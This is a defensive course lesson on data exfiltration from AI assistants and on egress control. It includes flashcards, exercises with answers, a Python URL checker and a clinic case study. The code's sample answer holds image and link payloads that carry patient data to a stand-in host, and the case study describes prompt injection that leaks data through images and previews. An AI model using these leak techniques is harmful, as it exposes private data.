@@ -1,0 +1,220 @@
+---
+id: exfiltration-and-egress
+level: P3
+tier: expert
+theme: security
+title: "How data leaves an AI system, and how to control the way out"
+outcome: "List every channel through which an AI system can send data out, including the ones nobody built on purpose, estimate how much each can carry, and design outbound controls that are narrow and testable."
+answer: "Data leaves through tool calls, links, images, previews, logs and even web address lookups. Control the exits: allow only named destinations, let nothing load by itself, and test with planted markers."
+why_it_matters: "You cannot stop a model from being fooled, but data theft needs an exit. Exits are few, they can be listed, and closing them protects against attacks nobody has invented yet."
+hours: 3
+gap_tags: []
+primary_resource: owasp-sensitive-information-disclosure
+alternates: [simon-willison-prompt-injection, ncsc-secure-ai-guidelines]
+format: deep
+key_terms: [data-exfiltration, firewall, prompt-injection, dns]
+check:
+  type: mcq
+  question_ids: [exfiltration-and-egress-1, exfiltration-and-egress-2, exfiltration-and-egress-3]
+flashcards:
+  - q: "What is egress control?"
+    a: "Rules on where a system may send data. By default nothing may leave, and named destinations are allowed for named purposes."
+  - q: "How can an image leak data?"
+    a: "The model writes an image link whose address contains private text. The browser loads it at once and sends the text to the attacker's server."
+  - q: "Why are link previews an exit?"
+    a: "Chat apps and email servers open links to build a preview. The request happens without any click."
+  - q: "Why can an allowed domain still leak?"
+    a: "If anyone can create pages, forms or files on it, an attacker can receive data there. Allow exact paths or accounts, not whole platforms."
+  - q: "How can a name lookup carry data?"
+    a: "Asking for the address of \"secret-text.example.net\" sends the text to whoever runs example.net, even if the connection itself is blocked."
+  - q: "What is a canary?"
+    a: "A unique, harmless marker planted in private data. If it appears in outgoing traffic, something leaks."
+  - q: "Where must the check run?"
+    a: "Outside the model and outside code that the model writes, for example in a network proxy."
+exercise:
+  title: "How much fits through?"
+  setup: "An assistant may show links to one approved domain. The address may hold up to 2,000 characters. The assistant's context contains a customer record of 900 characters."
+  questions:
+    - q: "Can a single link carry the record?"
+      a: "Yes, easily. 900 characters fit into 2,000, even after encoding makes them about a third longer (1,200)."
+    - q: "The approved domain is a public form service. Is the allowlist useful?"
+      a: "Hardly. An attacker can own a form there and read what arrives."
+    - q: "You allow only fixed links from a list of 64 help pages. How much can one link reveal?"
+      a: "The choice among 64 pages carries log2(64) = 6 bits, less than one letter of coded text."
+    - q: "How many such links would the attacker need for the record at 5 bits per letter?"
+      a: "900 × 5 ÷ 6 = 750 links. That is slow and easy to notice."
+ask:
+  - "How does data leak out of an AI assistant?"
+  - "How do I set up an allowlist that really works?"
+  - "How can I test for leaks safely?"
+explain_in_interview:
+  answer: "I assume that the model can be fooled, so I look at the exits. First I list them: tools that send, links and images in the answer, previews, code with network access, logs, and lookups of web addresses. For each I ask who could receive the data and how much fits. Then I close by default. Rendered answers load nothing from outside, links are limited to known pages without free parameters, and tools use fixed destinations. Generated code runs without a network, or through a proxy that allows named hosts. The check sits outside the model. An allowlist of whole platforms is weak, because attackers can have accounts there too. Finally I plant markers in test data and look for them in all outgoing traffic."
+  follow_up: "Your allowlist includes a large cloud storage domain. Is that a problem?"
+  follow_up_answer: "Yes, if anyone can create a bucket there. The domain is trusted, but the account behind it may be the attacker's. I allow only our own bucket names, use credentials that work only for our account, and let the proxy check the full path, not only the host."
+drafted_with_ai: true
+reviewed_by: "Pending owner review"
+reviewed_on: 2026-12-22
+---
+
+## What it is
+
+**Exfiltration** is data leaving a system without permission. **Egress** is any outgoing traffic. An attacker who controls what a model writes has only won when the result reaches them. So look at the exits.
+
+The security architecture lesson says that a flow becomes dangerous when private data, untrusted content and a way out come together. The way out is the easiest of the three to remove, if you know where it is.
+
+The example is a clinic group. Its assistant answers staff questions from patient files, reads incoming letters, and shows its answers in a web page and in a chat app.
+
+```flow
+title: More exits than the diagram shows
+Assistant -> Tools that send | planned
+Assistant -> Links and images in answers | often forgotten
+Assistant -> Generated code | network access
+Links and images in answers -> Browser loads them
+Links and images in answers -> Chat app builds a preview
+Tools that send -> Outside world
+Generated code -> Outside world
+Browser loads them -> Outside world
+Chat app builds a preview -> Outside world
+```
+
+## How it works
+
+### List the exits
+
+| Exit | Needs a click? | Typical control |
+| --- | --- | --- |
+| Email, message and ticket tools | No | Known recipients, approval |
+| Web fetch tool | No | Named hosts and paths, no private data in the address |
+| Images in rendered answers | No | Load only from your own server |
+| Links in answers | Yes | Known pages, show the full address |
+| Link previews in chat and email | No | Switch off previews for the assistant |
+| Generated code | No | No network, or a strict proxy |
+| Name lookups (DNS) | No | Only through your own resolver |
+| Logs and error reports to a provider | No | Mask private data first |
+| Shared files and calendar entries | No | No sharing outside the organisation |
+
+Go through the list with the people who run the interface and the network, not only with the AI team. Two of these exits are usually a surprise.
+
+### Close by default
+
+Allow a destination only for a named purpose. And allow it narrowly:
+
+- **host and path**, not only the host;
+- **your own account** on a shared platform, not the whole platform;
+- **fixed values**, chosen from a list, instead of free text in an address.
+
+### Put the check outside
+
+A system prompt that says "never send data to other domains" is a request. A proxy that refuses the connection is a control. The same holds for code in the same sandbox as the generated code: what runs beside the attacker can be changed by the attacker.
+
+### Plant a marker
+
+Put a unique string such as `CANARY-7F3A` into a test patient's file. Search for it in all outgoing traffic, logs and tickets, also in common encodings. If it turns up outside, you have found an exit, with no harm done.
+
+## Under the hood
+
+### Check an answer before it is shown
+
+This function takes the text a model wrote and decides what to do with every address in it. It uses exact rules and does not try to guess intent.
+
+```python
+import re
+from math import log2
+from urllib.parse import urlsplit
+
+ALLOWED_PAGES = {("help.clinic.example", "/opening-hours"), ("help.clinic.example", "/prescriptions"),
+                 ("intranet.clinic.example", "/forms")}
+OWN_IMAGES = "cdn.clinic.example"
+
+def verdict(url, is_image):
+    u = urlsplit(url)
+    if u.scheme != "https":
+        return "remove: not https"
+    if "@" in u.netloc or u.port:
+        return "remove: unusual address"
+    if is_image:
+        return "keep" if u.hostname == OWN_IMAGES and not u.query else "remove: outside image"
+    if (u.hostname, u.path) not in ALLOWED_PAGES:
+        return "remove: page not on the list"
+    if u.query or u.fragment:
+        return "remove: free text in the address"
+    return "keep"
+
+answer = """See [hours](https://help.clinic.example/opening-hours).
+![x](https://img.example.net/p.png?d=Smith%20HIV%20positive)
+[more](https://help.clinic.example/opening-hours?note=Smith%20HIV%20positive)
+[form](https://help.clinic.example.evil.example/forms)
+![logo](https://cdn.clinic.example/logo.png)"""
+
+for mark, text, url in re.findall(r"(!?)\[([^\]]*)\]\((\S+?)\)", answer):
+    print(f"{'image' if mark else 'link':<6}{verdict(url, bool(mark)):<36}{url[:52]}")
+
+print("one choice among 3 pages reveals at most", round(log2(3), 1), "bits")
+print("a 2,000-character address carries up to", round(1_500 * 8 / 1_000), "thousand bits")
+```
+
+Two of five survive. The third line is the interesting one: the page is on the list, but its address carries a note. And the fourth uses a host name that only starts like the real one, which a check for "contains clinic.example" would accept.
+
+### Capacity: from a pipe to a drip
+
+An address of 2,000 characters carries a whole record at once. A choice among 64 fixed pages carries 6 bits. You will rarely bring an exit to zero, but reducing it from thousands of bits to a few per message changes the game. The attack becomes slow, needs many messages, and shows in the logs. Limit the number of links per session as well.
+
+### Encodings
+
+Attackers do not send "Smith HIV positive" in plain letters. They encode it, split it over several requests, or swap letters. So searching outgoing text for private words finds accidents and lazy attacks. It is worth doing, for accidents are common. But the real control is the destination, because that cannot be disguised.
+
+### Shared platforms
+
+A rule that allows a large file, form or cloud service allows its millions of customers too. Three ways to narrow it:
+
+1. Check the full path or account name in the proxy.
+2. Give the tool a credential that only works for your own account, and strip any other credential on the way out.
+3. Put a small service of your own in between, which offers one action, such as "save this report to our folder".
+
+## A worked example
+
+The clinic group tests its assistant before opening it to 2,000 staff.
+
+1. **Inventory.** The diagram shows two exits, email and ticket. The workshop finds nine.
+2. **Marker.** A test patient's file gets a canary. A letter with hidden instructions asks the assistant to show a small image.
+3. **Web page.** The image is loaded, and the canary arrives at the test server in under a second. Nobody clicked anything.
+4. **Chat app.** The web page is fixed first. In the chat app the answer contains only a link, and still the canary arrives: the app's server fetched the page for a preview.
+5. **Fixes.** The page loads images only from the clinic's own server, enforced by the browser's content policy as well as by the function above. Previews are switched off for the assistant. Links come from a list of 48 pages, without parameters.
+6. **Fetch tool.** It allowed a public form service for "patient surveys". Now it allows one form by its exact path.
+7. **Logs.** Full prompts went to an outside monitoring service. Names and dates of birth are now masked before sending, and access is limited.
+8. **Retest.** Forty letters with injected requests: 11 fool the model into trying, and no canary leaves.
+
+The canaries stay in place. An alert fires if one is ever seen in outgoing traffic.
+
+## How it fails in production
+
+- **A new interface.** The answer appears in a mobile app that renders images by itself. The check was in the web page only.
+- **Redirects.** An approved page forwards to any address given in a parameter.
+- **"Temporary" access.** Someone opens the sandbox's network for an installation in May. In October it is still open.
+- **Two steps.** The assistant writes private text into a shared calendar entry, and an outsider with access to the calendar reads it.
+- **Logging as a leak.** The security log stores the full stolen text, and more people can read the log than the file.
+
+## Common mistakes
+
+- **Checking whether an address contains your domain.** Parse it and compare host and path exactly.
+- **Relying on a list of bad domains.** There are always new ones.
+- **Trusting users to notice.** Nobody reads a 300-character address.
+- **Closing tools and forgetting the display.**
+- **Testing with real data.** A canary in a fake record proves the same.
+
+## Original sources
+
+- Greshake and others, *Not What You've Signed Up For* (AISec 2023): remote control and data theft through retrieved content.
+- Lampson, *A Note on the Confinement Problem* (Communications of the ACM, 1973): the first list of hidden channels.
+- Reddy and Gujral, *EchoLeak: The First Real-World Zero-Click Prompt Injection Exploit in a Production LLM System* (2025).
+- W3C, *Content Security Policy Level 3*: how a browser can be told what it may load.
+- MITRE ATT&CK, tactic TA0010, *Exfiltration*.
+
+## Practice
+
+1. Write the exit list for one assistant you use. Ask the network team which entries you missed.
+2. Extend the function so that it limits an answer to three links, and test it with ten.
+3. Compute the capacity of each exit on your list, in characters per message.
+4. Plant a canary in a test record and search your logs, tickets and monitoring for it a day later.
+
+**You are done when you can** list exits beyond the planned tools, tell a wide allowlist from a narrow one, and prove with a marker that an exit is closed.
